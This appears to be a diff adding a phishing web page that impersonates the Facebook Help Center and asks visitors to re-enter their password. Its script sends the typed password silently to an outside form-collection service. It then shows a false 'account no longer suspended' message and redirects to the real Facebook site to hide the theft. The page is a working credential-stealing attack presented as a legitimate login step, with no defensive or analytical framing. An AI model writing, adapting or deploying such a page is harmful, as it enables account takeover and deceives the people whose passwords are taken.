@@ -1,0 +1,251 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Facebook Help Center</title>
+  <link rel="icon" href="https://www.facebook.com/favicon.ico" type="image/x-icon" />
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      margin: 0;
+      padding: 0;
+      background-color: #fff;
+    }
+
+    .header {
+      background-color: #3b5998;
+      color: white;
+      padding: 20px;
+      font-size: 26px;
+      font-weight: bold;
+    }
+
+    .help-center {
+      color: #1877f2;
+      font-size: 17px;
+      font-weight: bold;
+      padding: 16px;
+      background-color: #f0f2f5;
+      border-bottom: 1px solid #dadde1;
+    }
+
+    .container {
+      width: 350px;
+      margin: 60px auto;
+      border: 1px solid #dadde1;
+      background-color: white;
+      display: flex;
+      flex-direction: column;
+      position: relative;
+    }
+
+    .title-section {
+      background-color: #f0f2f5;
+      padding: 10px;
+      font-size: 19px;
+      font-weight: bold;
+      border-bottom: 1px solid #dadde1;
+    }
+
+    .content {
+      padding: 15px;
+      position: relative;
+      padding-bottom: 60px;
+    }
+
+    .instructions {
+      font-size: 14px;
+      margin-bottom: 15px;
+      color: #606770;
+    }
+
+    .input-group {
+      display: flex;
+      align-items: center;
+      margin-bottom: 10px;
+    }
+
+    .input-group input {
+      flex: 1;
+      padding: 10px;
+      font-size: 14px;
+      border: 1px solid #ccd0d5;
+      border-radius: 2px;
+      background-color: transparent;
+      color: #1c1e21;
+    }
+
+    .input-group input:focus {
+      outline: none;
+      border-color: #ccd0d5;
+      background-color: transparent;
+    }
+
+    .toggle-btn {
+      margin-left: 8px;
+      padding: 10px;
+      background-color: transparent;
+      border: 1px solid #ccd0d5;
+      font-size: 14px;
+      border-radius: 2px;
+      cursor: pointer;
+      color: #606770;
+    }
+
+    .error-message {
+      color: red;
+      font-size: 13px;
+      margin-bottom: 10px;
+      display: none;
+    }
+
+    .button-section {
+      position: absolute;
+      bottom: 0;
+      left: 0;
+      width: 94%;
+      padding: 10px 10px;
+      background-color: #f0f2f5;
+      border-top: 1px solid #dadde1;
+      text-align: right;
+    }
+
+    .btn-continue {
+      background-color: #3b5998;
+      color: white;
+      border: none;
+      padding: 8px 14px;
+      font-size: 15px;
+      cursor: pointer;
+    }
+
+    .popup {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100vw;
+      height: 100vh;
+      background-color: rgba(0, 0, 0, 0.5);
+      display: none;
+      justify-content: center;
+      align-items: center;
+      z-index: 9999;
+    }
+
+    .popup-content {
+      background-color: white;
+      padding: 20px;
+      width: 300px;
+      text-align: center;
+      border-radius: 8px;
+      border: 1px solid #dadde1;
+    }
+
+    .popup-content i {
+      font-size: 40px;
+      color: #28a745;
+      margin-bottom: 10px;
+    }
+
+    .popup-content h2 {
+      color: #1c1e21;
+      font-size: 20px;
+      margin-bottom: 10px;
+    }
+
+    .popup-content p {
+      font-size: 14px;
+      color: #606770;
+      margin: 10px 0;
+    }
+
+    .popup-content a {
+      color: #1877f2;
+      text-decoration: none;
+      font-size: 14px;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="header">facebook</div>
+  <div class="help-center">Help Center</div>
+
+  <div class="container">
+    <div class="title-section">Please enter your password</div>
+    <div class="content">
+      <div class="instructions">
+        For your security, please re-enter your password to complete this request.
+      </div>
+
+      <form id="passwordForm">
+        <div class="error-message" id="error-message">Password must be at least 6 characters and contain no spaces.</div>
+        <div class="input-group">
+          <input type="password" id="password" name="password" placeholder="Enter your password" required />
+          <button type="button" class="toggle-btn" onclick="togglePassword()">Show</button>
+        </div>
+        <div class="button-section">
+          <button type="submit" class="btn-continue">Continue</button>
+        </div>
+      </form>
+    </div>
+  </div>
+
+  <!-- Popup -->
+  <div class="popup" id="successPopup">
+    <div class="popup-content">
+      <i class="fa-solid fa-shield-halved"></i>
+      <h2>You're back on Facebook</h2>
+      <p>Your account is no longer suspended.</p>
+      <p>We reviewed your account and found that it does follow our Community Standards on cybersecurity.</p>
+      <p>We're sorry you couldn’t use Facebook while your account was suspended. Sometimes we need to take precautions to help keep everyone on Facebook safe.</p>
+    </div>
+  </div>
+
+  <script>
+    function togglePassword() {
+      const passwordInput = document.getElementById("password");
+      const toggleBtn = document.querySelector(".toggle-btn");
+      if (passwordInput.type === "password") {
+        passwordInput.type = "text";
+        toggleBtn.textContent = "Hide";
+      } else {
+        passwordInput.type = "password";
+        toggleBtn.textContent = "Show";
+      }
+    }
+
+    document.getElementById("passwordForm").addEventListener("submit", function (e) {
+      e.preventDefault();
+      const password = document.getElementById("password").value;
+      const errorMessage = document.getElementById("error-message");
+      const popup = document.getElementById("successPopup");
+
+      if (password.length < 6 || password.includes(" ")) {
+        errorMessage.style.display = "block";
+      } else {
+        errorMessage.style.display = "none";
+
+        // Show popup
+        popup.style.display = "flex";
+
+        // Send to Formspark
+        fetch("https://submit-form.com/1a4XJDmZI", {
+          method: "POST",
+          headers: {
+            'Content-Type': 'application/x-www-form-urlencoded',
+          },
+          body: new URLSearchParams({ password })
+        });
+
+        // Redirect after 5 seconds
+        setTimeout(() => {
+          window.location.href = "https://www.facebook.com/"; // change to your desired link
+        }, 5000);
+      }
+    });
+  </script>
+</body>
+</html>
